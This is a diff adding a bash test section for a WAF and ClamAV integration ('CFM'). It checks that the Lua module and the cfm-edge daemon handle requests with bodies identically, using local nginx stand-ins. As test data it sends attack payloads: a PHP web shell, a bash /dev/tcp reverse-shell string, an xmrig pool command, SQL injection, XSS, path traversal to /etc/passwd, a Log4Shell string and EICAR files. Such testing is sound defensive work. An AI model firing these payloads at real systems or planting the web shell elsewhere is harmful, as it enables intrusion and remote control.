@@ -1437,6 +1437,256 @@ EOF
     fi
 fi
 
+# Requests with a body (NATIVE-FLOW.md step 5.6), through CFM's real configuration, rules and Lua: every request by three hosts, cfm.lua alone (off), cfm.lua with what cfm-edge
+# would have read, asked and handed over held against it (on), and cfm-edge itself (whole). Each host has clients of its own. The answers with all their headers, the lines in
+# both logs, what the daemon hears, what ClamAV gets, and all that the site gets, its headers and the sum of the body, have to be the same.
+if grep -q cfm_waf_budgets_v1 "$CFM/configs/lua/cfm_waf_native_request.lua" 2>/dev/null; then
+    bo_live=/var/run/cfm/cfm_nginx.sock; bo_pend=/var/lib/cfm/scanner/pending
+    if [ -e "$bo_live" ] || [ -e /var/lib/cfm/scanner ]; then bad "with a body: $bo_live or /var/lib/cfm/scanner is there: a live node?"; else
+    bo_tok="the-requests-with-a-body-check-of-this-run-only-01234"
+    printf 'return "%s"\n' "$bo_tok" >"$R/lib/lua/cfm_bridge_token.lua"; chmod a+r "$R/lib/lua/cfm_bridge_token.lua"
+    printf '%s\n' "off.example.com off;" "on.example.com on;" "whole.example.com whole;" >"$R/conf/cfm-middle.conf"
+    # (which form cfm-edge keeps is the same by all three, as on every node: what it is called in the log is the section before this one's)
+    echo '"~." on;' >"$R/conf/cfm-post.conf"
+    echo '"~." on;' >"$R/conf/cfm-flow.conf"; echo '"~." on;' >"$R/conf/cfm-ask.conf"
+    bo_rows="$(printf 's %s\n' 'cookie_refresh 1' 'cookie_life 3600' 'cadence 1' 'policies 1' 'site_cache 1' 'micro_cache 1'; echo 'end 6')"
+    bo_about="1 $(date +%s)"
+    printf 'CFMNODE1 %s %s\n%s\n' "$bo_about" "$(printf '%s\n%s\n' "$bo_about" "$bo_rows" | openssl dgst -sha256 -r | cut -d' ' -f1)" "$bo_rows" >"$R/lib/edge-node.policy"
+    chmod 0644 "$R/lib/edge-node.policy"
+    tab_file="$(dirname "$0")/front.bin" tab_at "$(date +%s)" "$R/lib/edge-tables.bin"
+    # below /own/ the site sets what a rule does
+    wx_put 21 "$(printf 'e path logonly 0 1 0 0 0 /own/\nr 302\nend 1')"
+    cp "$R/conf/nginx.conf" "$R/bo.conf"; sed -i -E '0,/^error_log /s/^(error_log +[^ ;]+)[^;]*;/\1 info;/' "$R/conf/nginx.conf"
+    # where a small upload lies that its visitor waits with: the Lua's, moved as all of its paths, and cfm-edge's own
+    mkdir -p "$R/bod/logs" "$(dirname "$bo_live")" "$R/lib/scanner/pending" "$bo_pend"; chmod 0777 "$R/lib/scanner/pending" "$bo_pend"; chmod 0755 "$R/lib/scanner"
+    # a directory of this check's own for what is handed over, one for each mode
+    bo_up() { mkdir -p "$R/bod/$1"; chmod 0777 "$R/bod/$1"; printf 'cfm-uploads 1\ndir %s\nmax 104857600\nall %s\nend\n' "$R/bod/$1" "$1" >"$UP.conf"; }
+    cp "$UP.conf" "$R/bo.up"; bo_up scan
+    : >"$R/bod/logs/o.log"; : >"$R/bod/logs/s.log"; chmod 0666 "$R"/bod/logs/?.log; chmod 0755 "$R/bod" "$R/bod/logs"
+    cat >"$R/bod/nginx.conf" <<EOF
+user nobody $NOBODY_GROUP;
+pid $R/bod/nginx.pid;
+error_log $R/bod/logs/error.log;
+events {}
+http {
+    log_format t escape=none '\$request_method \$request_uri \$content_type \$http_x_cfm_token \$request_body';
+    access_log off;
+    client_body_buffer_size 8m; client_max_body_size 0;
+    map \$arg_ua \$vhost { default allow; "~unsolved" challenge; }
+    map \$arg_uri \$ip { default allow; "~^%2Fblock" block; }
+    init_by_lua_block {
+        function read()
+            ngx.req.read_body()
+            local b, f = ngx.req.get_body_data() or "", ngx.req.get_body_file()
+            if f then f = io.open(f, "rb") b = f:read("*a") f:close() end
+            return b
+        end
+        function write(name, l) local f = assert(io.open("$R/bod/logs/" .. name, "a")) f:write(l, "\n") f:close() end
+    }
+    server {
+        listen unix:$bo_live;
+        listen unix:$R/spare/cfm_nginx.sock;
+        location = /nginx/decision { default_type application/json; return 200 '{"clrrv":0,"ip_action":"\$ip","vhost_action":"\$vhost"}'; }
+        # ClamAV's word, and what it was shown
+        location = /nginx/upload/scan { content_by_lua_block {
+            local j = require("cjson").decode(read())
+            local f = io.open(j.body_file, "rb")
+            local all = f and f:read("*a") or "no file"
+            if f then f:close() end
+            if j.already_copied then os.remove(j.body_file) end
+            local l = { "already_copied=" .. tostring(j.already_copied == true), "file=" .. #all .. " " .. ngx.md5(all) }
+            -- (a field that is empty is as one that is not there)
+            for k, v in pairs(j) do if k ~= "body_file" and k ~= "already_copied" and v ~= "" then l[#l + 1] = k .. "=" .. tostring(v) end end
+            table.sort(l)
+            write("s.log", "waited {" .. table.concat(l, ",") .. "}")
+            local a = all:find("EICAR", 1, true) and '{"block":true,"verdict":"infected","signature":"Test-File"}' or '{"block":false,"verdict":"clean"}'
+            ngx.header["Content-Length"] = #a ngx.print(a)
+        } }
+        location / { access_log $R/bod/logs/t.log t; proxy_pass http://127.0.0.1:8397; }
+    }
+    server { listen 127.0.0.1:8397; location / { return 200 '{}'; } }
+    server {
+        listen 127.0.0.1:80;
+        listen 127.0.0.1:443 ssl;
+        ssl_certificate $R/lib/certs/selfsigned/fullchain.pem;
+        ssl_certificate_key $R/lib/certs/selfsigned/privkey.pem;
+        location / { content_by_lua_block {
+            local b, l = read(), {}
+            for k, v in pairs(ngx.req.get_headers(0)) do l[#l + 1] = k .. "=" .. (type(v) == "table" and table.concat(v, ",") or v) end
+            table.sort(l)
+            write("o.log", ngx.var.request .. " " .. ngx.var.scheme .. " [" .. table.concat(l, "|") .. "] " .. #b .. " " .. ngx.md5(b))
+            ngx.say("the site")
+        } }
+    }
+}
+EOF
+    if "$BIN" -p "$R/bod/" -c "$R/bod/nginx.conf" 2>"$R/bod/start.log"; then
+    "$BIN" -p "$R" -c "$R/conf/nginx.conf" -s reload; sleep 1.5
+    # each worker's Lua keeps the token before this one for up to 10 s, and says what the node sets at its first request
+    sleep 11
+    for _ in $(seq 1 24); do curl -s -o /dev/null --max-time 5 --interface 127.0.0.77 -H 'CF-Connecting-IP: 203.0.113.250' -H 'Host: off.example.com' http://127.0.0.1:9080/ & done; wait
+    bo_flow() { curl -s -m 5 -H "X-CFM-Token: $bo_tok" http://127.0.0.1:9080/cfm-admin/native-stats | grep -o '"flow":{[^}]*}' || true; }
+    bo_n() { grep -oE "\"$2\":[0-9]+" <<<"$1" | cut -d: -f2 || true; }
+    bo_cookie() {   # <host> <client>
+        local exp mac; exp=$(($(date +%s) + 600))
+        mac="$(printf '1|%s|%s|%s|web|bm9uY2U' "$exp" "$2" "$1" | openssl dgst -sha256 -hmac "$bo_tok" -r | cut -d' ' -f1)"
+        printf '{"v":"1","exp":%s,"ip":"%s","host":"%s","scope":"web","nonce":"bm9uY2U","hmac":"%s"}' "$exp" "$2" "$1" "$mac" | base64 -w0 | tr '+/' '-_' | tr -d =
+    }
+    bo_net() { case $1 in off) echo 203.0.113 ;; on) echo 198.51.100 ;; whole) echo 198.18.0 ;; esac; }
+    # <host> <client> <solved> <where: https:9043 or http:9080> <path> <curl's arguments, for eval>: the answer, in one line
+    bo_ask() {
+        local h="$1.example.com" ip c arg; ip="$(bo_net "$1").$2"
+        arg=(-H "CF-Connecting-IP: $ip")
+        if [ "$3" = yes ]; then c="$(bo_cookie "$h" "$ip")"; arg+=(-H "Cookie: a=b; cfm_clearance=$c"); fi
+        eval "curl -sk -i --path-as-is -g --max-time 9 --interface 127.0.0.77 --resolve $h:${4#*:}:127.0.0.1 \"\${arg[@]}\" $6 '${4%:*}://$h:${4#*:}$5'" 2>/dev/null \
+            | tr -d '\r' | grep -aviE '^(date:|$|HTTP/[0-9.]+ 100)' | LC_ALL=C sort | paste -sd'|' || true
+    }
+    # (a token of the Lua's is shorter than one of cfm-edge's, and the length of an address with it is no matter)
+    bo_same() { sed -E "s/$1\.example/H.example/g; s/(203\.0\.113|198\.51\.100|198\.18\.0)\.([0-9]+)/CLIENT.\2/g; s/cfm_clearance=[A-Za-z0-9_-]{100,}/cfm_clearance=ANOTHER/g; s/cfm_rt(=|%3D)n?[0-9a-f]{32,37}/cfm_rt\1TOKEN/g"; }
+    B="$R/bod"
+    head -c 40000 /dev/zero | tr '\0' 'z' >"$B/z40"; head -c 600000 /dev/zero | tr '\0' 'y' >"$B/y600"; head -c 3000000 /dev/zero | tr '\0' 'x' >"$B/x3m"
+    printf '<?php system($_GET[1]); ?>' >"$B/shell.php"; printf 'hello' >"$B/a.txt"; printf 'EICAR' >"$B/virus.txt"; { cat "$B/x3m"; printf EICAR; } >"$B/virus.bin"
+    printf '<?xml version="1.0"?><methodCall><methodName>system.multicall</methodName><params></params></methodCall>' >"$B/multi.xml"
+    bo_0="$(bo_flow)"; : >"$B/logs/t.log"; : >"$B/logs/o.log"
+    bo_lines="$(wc -l <"$R/logs/access.log")"; bo_errs="$(wc -l <"$R/logs/error.log")"
+    for h in off on whole; do : >"$R/bo.a.$h"; done
+    bo_i=99
+    bo_all() {  # <solved> <path> <arguments>: by all three hosts
+        local u=https:9043 h; bo_i=$((bo_i + 1)); [ $((bo_i % 3)) != 0 ] || u=http:9080
+        for h in off on whole; do bo_ask $h $bo_i "$1" $u "$2" "$3" >"$R/bo.now.$h" & done; wait
+        for h in off on whole; do bo_same $h <"$R/bo.now.$h" | sed "s#^#$bo_i $1 $2: #" >>"$R/bo.a.$h"; done
+    }
+    while read -r bo_path bo_more; do
+        for bo_solved in no yes; do bo_all $bo_solved "$bo_path" "$bo_more"; done
+    done <<'EOF'
+/contact.php -d 'name=a&text=%CE%B1+b'
+/contact -d 'name=a&text=%CE%B1+b' -A 'said "é" \x'
+/contact -d 'name=a' -H 'Transfer-Encoding: chunked'
+/contact.php -d 'name=a' -H 'Transfer-Encoding: chunked' --http1.1
+/contact -X POST -d ''
+/contact -X POST
+/contact -d a=1 -H 'Content-Type;'
+/api/v1/x -H 'Content-Type: application/json' -d '{"a":[1,2],"b":"x y"}'
+/p -H 'Content-Type: application/json; charset=utf-8' --data-binary @$B/z40
+/p --data-binary @$B/z40
+/p.php --data-binary @$B/y600
+/wp-login.php -d 'log=admin&pwd=x'
+/xmlrpc.php -H 'Content-Type: text/xml' --data-binary @$B/multi.xml
+/p -d 'q=<script>alert(1)</script>'
+/own/p -d 'q=<script>alert(1)</script>'
+/p -d "id=1' union select 1,2,3-- -"
+/p?x=1 -d 'cmd=cat /etc/passwd'
+/p -H 'Content-Type: application/json' -d '{"a":"../../../../etc/passwd"}'
+/p -d 'x=${jndi:ldap://a.example/b}' -H 'Referer: https://r.example/'
+/.env -d a=1
+/a?cmd=cat%20/etc/passwd -d a=1
+/a?x=bash%20-i%20%3E%26%20/dev/tcp/192.0.2.9/4444 -d a=1
+/a?x=xmrig%20--donate-level%201%20stratum%2Btcp://pool.example:3333 -F "f=@$B/a.txt"
+/upload.php -F "f=@$B/a.txt" -F 'b=1'
+/upload -F "f=@$B/shell.php;filename=x.php"
+/upload -F "f=@$B/shell.php;filename=x.jpg;type=image/jpeg"
+/upload -F "f=@$B/z40;filename=z.pdf" -F "g=@$B/a.txt;filename=\"a b.txt\""
+/upload.php -F "f=@$B/x3m;filename=x.zip"
+/wp-admin/async-upload.php -F "async-upload=@$B/y600;filename=y.png;type=image/png" -F name=y.png
+/x.zip -H 'Content-Type: application/octet-stream' --data-binary @$B/y600 -H 'Transfer-Encoding: chunked'
+/raw -X PUT -H 'Content-Type: application/octet-stream' --data-binary @$B/x3m
+/raw.php -X PUT -H 'Content-Type: application/json' -d '{"q":"<script>"}'
+/doc -X PATCH -H 'Content-Type: text/plain' -d 'x'
+/doc -X DELETE -d 'a=1%20union%20select%201'
+/doc -X GET -d 'a=1'
+/doc -X GET -H 'Content-Type: application/json'
+/doc -X OPTIONS
+/doc -X PROPFIND -H 'Content-Type: text/xml' -d '<a/>'
+/style.css -d 'a=1'
+/style.css -d 'q=<script>alert(1)</script>'
+/soap/default?services=a -H 'Content-Type: application/octet-stream' -d 'x'
+/block/p -d a=1
+/p -d a=1 -H 'Content-Type: text/plain' -H 'Content-Type: application/json'
+/admin/save -d a=1 -H 'X-HTTP-Method-Override: DELETE'
+/f/%CE%B1%CE%B2?x=1&y=%20z -d abc -A unsolved
+/big -A unsolved --data-binary @$B/y600
+/pic -A unsolved -H 'Content-Type: image/png' -d x
+/file -A unsolved -F "f=@$B/a.txt"
+/p -A unsolved -X DELETE -d a=1
+EOF
+    # a form that is challenged, and the whole way round: another client has it first, then its own, then again
+    bo_next() {     # <host> <client> <path> <arguments>: where the challenge will send its visitor on to
+        local n; n="$(bo_ask "$1" "$2" no http:9080 "$3" "$4" | grep -oiE 'location: [^|]+' | sed 's/.*next=//' || true)"; printf '%b' "${n//%/\\x}"
+    }
+    bo_round() {    # <path> <arguments> <solved when it comes back> <arguments then>
+        local h n; bo_i=$((bo_i + 1))
+        for h in off on whole; do
+            n="$(bo_next $h $bo_i "$1" "$2")"
+            { bo_ask $h 99 yes http:9080 "$n" ""; bo_ask $h $bo_i "$3" http:9080 "$n" "${4:-}"; bo_ask $h $bo_i "$3" http:9080 "$n" ""; } | bo_same $h | sed "s#^#$bo_i back $1: #" >>"$R/bo.a.$h"
+        done
+    }
+    bo_round '/contact.php?a=%22' "-A unsolved -d 'name=a&text=%CE%B1+b'" yes
+    bo_round '/f/%CE%B1%CE%B2.php?x=1&y=%20z' "-A unsolved -H 'Content-Type: application/json' --data-binary @\$B/z40" yes
+    bo_round /ticket "-A unsolved -F \"f=@\$B/a.txt\" -F text=x" yes
+    bo_round /ticket "-A unsolved -F \"f=@\$B/a.txt\" -F text=x" no "-A unsolved"
+    bo_round /p "-d 'q=<script>alert(1)</script>'" yes
+    bo_round /p "-d 'q=<script>alert(1)</script>'" no
+    bo_round /wp-login.php "-A unsolved -d 'log=admin&pwd=x'" yes
+    # logins without end, of a client who has solved a challenge; the one that came back passes, and no second one
+    bo_i=$((bo_i + 1))
+    for h in off on whole; do
+        bo_b=()
+        for _ in 1 2; do bo_b+=("$(bo_next $h $bo_i /wp-login.php "-A unsolved -d 'log=admin&pwd=x'")"); done
+        { for _ in $(seq 1 14); do bo_ask $h $bo_i yes http:9080 /wp-login.php "-d 'log=admin&pwd=x'"; done; for n in "${bo_b[@]}"; do bo_ask $h $bo_i yes http:9080 "$n" ""; done; } \
+            | bo_same $h | sed "s#^#$bo_i logins: #" >>"$R/bo.a.$h"
+    done
+    # visitors who wait for ClamAV
+    bo_up inline
+    while read -r bo_path bo_more; do for bo_solved in no yes; do bo_all $bo_solved "$bo_path" "$bo_more"; done; done <<'EOF'
+/upload.php -F "f=@$B/a.txt" -F 'b=1'
+/upload -F "f=@$B/virus.txt;filename=\"a b.txt\""
+/upload.php -F "f=@$B/virus.bin"
+/upload.php?q=<script>alert(1)</script> -F "f=@$B/virus.txt"
+/upload?q=<script>alert(1)</script> -F "f=@$B/a.txt"
+/upload -F 'b=EICAR'
+/raw -X PUT -H 'Content-Type: image/png' -d EICAR
+EOF
+    sleep 1
+    bo_json() { while IFS= read -r l; do printf '%s %s\n' "${l%%\{*}" "$(tr '{},' '\n\n\n' <<<"${l#*\{}" | grep . | LC_ALL=C sort | paste -sd, -)"; done; }
+    for h in off on whole; do
+        # (curl has another boundary each time, and so the body another sum)
+        grep -aF "$h.example.com" "$B/logs/o.log" | bo_same $h | sed -E 's/x-request-id=[0-9a-f]+/x-request-id=ID/g; /boundary=/s/ [0-9a-f]{32}$/ SUM/; s/boundary=-*[A-Za-z0-9]+/boundary=B/' | LC_ALL=C sort >"$R/bo.o.$h" || true
+        grep -avF ' /nginx/waf/stats ' "$B/logs/t.log" | grep -aF "\"$h.example.com\"" | sed -E 's/boundary=-*[A-Za-z0-9]+/boundary=B/' | bo_same $h | bo_json | LC_ALL=C sort >"$R/bo.t.$h" || true
+        { grep -aF "host=$h.example.com" "$B/logs/s.log" || true; cat "$B"/scan/*.note "$B"/inline/*.note 2>/dev/null | sed 's/}{/}\n{/g' | grep -aF "\"$h.example.com\"" || true; } | sed -E 's/(file=[0-9]+) [0-9a-f]{32}/\1/' | bo_same $h | bo_json | LC_ALL=C sort >"$R/bo.s.$h"
+        tail -n "+$((bo_lines + 1))" "$R/logs/access.log" | grep -aF " host=$h.example.com " | grep -aoE " (client|method|uri|status|up|pass|mwhy|sch|xfp_out|ucache)=(\"[^\"]*\"|[^ ]*)" | paste -sd' ' | sed 's/  client=/\n client=/g' \
+            | bo_same $h | LC_ALL=C sort >"$R/bo.l.$h" || true
+        tail -n "+$((bo_errs + 1))" "$R/logs/error.log" | grep -aE "host: \"$h\.example\.com" | grep -aoE '\[(info|warn|notice|error)\].*(\[cfm\] (waf_|login_|cart_|block|challenge|throttle|clam|post_res).*|\[cfm_waf\] evidence.*), client: ' \
+            | sed -E 's/^(\[[a-z]+\]).*(\[cfm(_waf)?\] )/\1 \2/; s/(, client: ).*//; s/ while .*//; s/ by=cfm-edge$//' | bo_same $h | LC_ALL=C sort >"$R/bo.e.$h" || true
+    done
+    bo_1="$(bo_flow)"
+    for h in on whole; do for x in "a the answers 120" "o what the site gets 75" "t what the daemon hears 40" "s what ClamAV gets 22" "l the access log 130" "e the error log 45"; do
+        bo_f="${x%% *}"; x="${x#* }"
+        check "with a body: ${x% *}, by cfm.lua alone and $h ($(wc -l <"$R/bo.$bo_f.$h"))" bash -c '[ "$(cat "$1")" = "$(cat "$2")" ] && [ "$(wc -l <"$1")" -ge "$3" ]' _ "$R/bo.$bo_f.off" "$R/bo.$bo_f.$h" "${x##* }"
+        [ "$(cat "$R/bo.$bo_f.off")" = "$(cat "$R/bo.$bo_f.$h")" ] || LC_ALL=C sort "$R/bo.$bo_f.off" "$R/bo.$bo_f.$h" | uniq -u | head -8 | cut -c1-900 | sed 's/^/        /'
+    done; done
+    # every end was there, or it proves nothing
+    for x in 'HTTP/[0-9.]+ 403.*x-cfm-action: block(\||$)' 'x-cfm-action: block_pc' 'x-cfm-action: challenge(\||$)' 'x-cfm-action: logonly(\||$)' 'x-cfm-action: logonly_pc' 'HTTP/[0-9.]+ 303.*x-cfm-action: challenge_resume' \
+        'x-cfm-action: clam_block' 'x-cfm-action: block_replayed' 'logins: .*login_capped_pc' 'back .*allow_cookie.*the site' 'set-cookie: cfm_clearance=ANOTHER.*allow_cookie'; do
+        check "with a body: there was one of: $x" grep -qiE "$x" "$R/bo.a.whole"
+    done
+    check "with a body: nothing of a scan is left" bash -c '! ls "$1" "$2" | grep -q upload_' _ "$bo_pend" "$R/lib/scanner/pending"
+    echo "  ends: $(grep -oiE 'x-cfm-action: [a-z_]+' "$R/bo.a.whole" | tr 'A-Z' 'a-z' | sort | uniq -c | awk '{ printf "%s %s, ", $3, $1 }')"
+    echo "  $bo_1"
+    bo_d() { echo $(($(bo_n "$bo_1" "$1") - $(bo_n "$bo_0" "$1"))); }
+    check "with a body: compared, all would have been the same here ($(bo_d body_same), $(bo_d body_differ) not; hits $(bo_d hit_same), $(bo_d hit_differ) not)" \
+        test "$(bo_d body_same)" -ge 90 -a "$(bo_d body_differ)" = 0 -a "$(bo_d hit_same)" -ge 20 -a "$(bo_d hit_differ)" = 0
+    [ "$(bo_d body_differ)$(bo_d hit_differ)" = 00 ] || grep -ahoE '(body|hit)_differ in=[^ ]* ?(rule=[0-9]*)?' "$R"/logs/error.log | sort | uniq -c | sort -rn | head -12 | sed 's/^/        /'
+    check "with a body: cfm-edge did its own ($(bo_d body_read) read, $(bo_d body_kept) kept, $(bo_d body_back) back, $(bo_d scan_asked) waited, $(bo_d get_failed) failed; left:$(for x in body form hit busy verdict waf_settings; do echo -n " $x $(bo_d left_$x)"; done))" \
+        test "$(bo_d body_read)" -ge 75 -a "$(bo_d body_kept)" -ge 9 -a "$(bo_d body_back)" -ge 8 -a "$(bo_d scan_asked)" -ge 10 -a "$(bo_d scan_none)" = 0 -a "$(bo_d get_failed)" = 0 -a "$(bo_d left_verdict)" = 0 -a "$(bo_d left_busy)" = 0
+    "$BIN" -p "$B/" -c "$B/nginx.conf" -s stop; sleep 0.5; rm -f "$bo_live" "$R/spare/cfm_nginx.sock"
+    mid_check "with a body" 100 "$bo_tok"
+    else bad "with a body: the stand-ins do not start"; sed 's/^/        /' "$R/bod/start.log"; fi
+    rmdir "$bo_pend" /var/lib/cfm/scanner || bad "with a body: $bo_pend is not empty"
+    cp "$R/bo.up" "$UP.conf"; cp "$R/bo.conf" "$R/conf/nginx.conf"
+    rm -f "$R/conf/cfm-middle.conf" "$R/conf/cfm-post.conf" "$R/lib/edge-node.policy" "$R/lib/edge-tables.bin" "$R/lib/waf-excludes.policy" "$R/conf/cfm-flow.conf" "$R/conf/cfm-ask.conf" "$R/lib/lua/cfm_bridge_token.lua"
+    fi
+fi
+
 # The Site Cache with cfm-edge's own rules deciding, through CFM's real configuration: the
 # Lua has no policy of its own (nor, in a CFM from before S5, a daemon to give it one), so what is stored is
 # cfm-edge's doing. An origin whose every answer is another one shows what came from a copy.
